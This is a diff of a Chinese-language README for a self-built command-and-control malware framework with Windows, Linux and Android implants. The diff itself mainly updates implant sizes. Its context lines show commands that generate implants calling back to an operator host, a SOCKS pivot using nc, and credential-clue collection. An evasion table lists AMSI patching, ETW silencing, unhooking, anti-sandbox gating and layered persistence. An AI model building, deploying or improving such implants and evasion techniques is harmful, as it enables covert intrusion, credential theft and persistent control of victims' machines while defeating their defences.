@@ -3,8 +3,8 @@
 **版本 1.0.0** · 变更记录见 [CHANGELOG.md](CHANGELOG.md) · 许可证 [MIT](LICENSE)
 
 自研 C2（Command & Control）框架。一套 team server + 多传输植入体 + Web 控制台，
-服务端纯标准库（不装任何第三方包也能跑），植入体可编成 C# 原生 exe（加壳约 153 KB）、
-Linux 单文件 .py（约 73 KB）或 Android APK（约 36 KB）。
+服务端纯标准库（不装任何第三方包也能跑），植入体可编成 C# 原生 exe（加壳约 156 KB）、
+Linux 单文件 .py（约 74 KB）或 Android APK（约 36 KB）。
 
 对接自研图形化分控的 REST 接口见 **[docs/api-v2.md](docs/api-v2.md)**。
 
@@ -237,9 +237,12 @@ ssh -o ProxyCommand="nc -X 5 -x 127.0.0.1:1080 %h %p" user@10.0.0.50
 
 | 选项 | 体积 | 目标机要求 | 什么时候选 |
 |---|---|---|---|
-| C# 原生 exe | 约 153 KB（裸 353 KB） | .NET Framework 4.0+ | Windows 目标，默认选它 |
-| Linux 单文件 .py | 约 73 KB | python3（目标机需自带解释器） | Linux 目标 |
+| C# 原生 exe | 约 156 KB（裸 365 KB） | .NET Framework 4.0+ | Windows 目标，默认选它 |
+| Linux 单文件 .py | 约 74 KB | python3（目标机需自带解释器） | Linux 目标 |
 | Android APK | 约 36 KB | Android 5.0+ | 手机 |
+
+上表的体积是构建时的真实产物大小，控制台从 `/api/env` 的 `sizes` 字段读同一份数据渲染。
+构建过什么形态就显示什么，没构建过的显示「未构建」——不再有手写死的数字。
 
 端口由面板从服务端 `/api/env` 取实际监听值填好，不要手改。
 若与服务端真实监听不一致，点「生成」会弹窗拦截：端口错的载荷能构建、能运行，
@@ -449,7 +452,7 @@ shell cmd="wmic product get name,version" timeout=120
 | `reg` | `regread` `regwrite` `regdel` | 注册表读写删 |
 | `collect` | `collect` | 情报收集（主机/软件/自启动/服务/USB 历史/凭据线索） |
 
-分包的原因：体积就是特征。核心能力全部内置在 153 KB 的壳里，
+分包的原因：体积就是特征。核心能力全部内置在 156 KB 的壳里，
 更大的能力按包下发、用完卸掉，不必让常驻样本一直背着全部代码。
 
 ## 3.2 服务端 CLI（PowerShell）
@@ -631,7 +634,7 @@ python -m yitian.server.cli gen --host 10.0.0.5 --port 9101 --name yj_child
 做法：基础命令编进壳里，扩展能力做成包，上线后按需注入。
 
 ```powershell
-# 构建基础版（153 KB，94 条内置命令够用）
+# 构建基础版（156 KB，94 条内置命令够用）
 python -m yitian.server.cli gen --host 1.2.3.4 --lang cs --name yj_slim
 
 # 上线后按需注入
@@ -1214,7 +1217,7 @@ tools/                      运维与调试脚本
 | 层面 | 手段 | 效果 |
 |---|---|---|
 | 静态 | AST 压缩 + lzma + ChaCha20 + 多态 stub | 无源码、无字符串特征、每次哈希不同 |
-| 体积 | 加壳后 153 KB（裸 353 KB，压到 43%） | 壳把源码与字符串特征一起吃掉 |
+| 体积 | 加壳后 156 KB（裸 365 KB，压到 43%） | 壳把源码与字符串特征一起吃掉 |
 | 运行时 | 去 hook / AMSI 补丁 / ETW 静音 / PEB 伪装 | 绕过用户态检测 |
 | 行为 | 反沙箱门禁 + 长休眠 | 熬过自动分析 |
 | 持久化 | 6 种手法叠加 | 单点被清还有备份 |
